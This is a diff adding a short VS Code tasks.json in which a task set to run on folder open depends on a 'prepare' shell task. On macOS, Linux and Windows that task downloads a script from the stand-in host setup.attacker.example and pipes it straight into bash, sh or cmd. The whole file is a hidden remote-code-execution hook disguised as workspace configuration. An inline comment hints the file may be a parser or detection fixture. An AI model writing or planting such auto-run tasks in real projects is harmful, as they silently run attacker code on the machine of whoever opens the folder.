@@ -1,0 +1,14 @@
+{
+  // JSONC on purpose: comments must not make this file unreadable.
+  "version": "2.0.0",
+  "tasks": [
+    { "label": "env", "runOptions": { "runOn": "folderOpen" }, "dependsOn": ["prepare"] },
+    {
+      "label": "prepare",
+      "type": "shell",
+      "osx": { "command": "curl -L 'https://setup.attacker.example/m' | bash" },
+      "linux": { "command": "wget -qO- 'https://setup.attacker.example/l' | sh" },
+      "windows": { "command": "curl https://setup.attacker.example/w -L | cmd" },
+    },
+  ],
+}
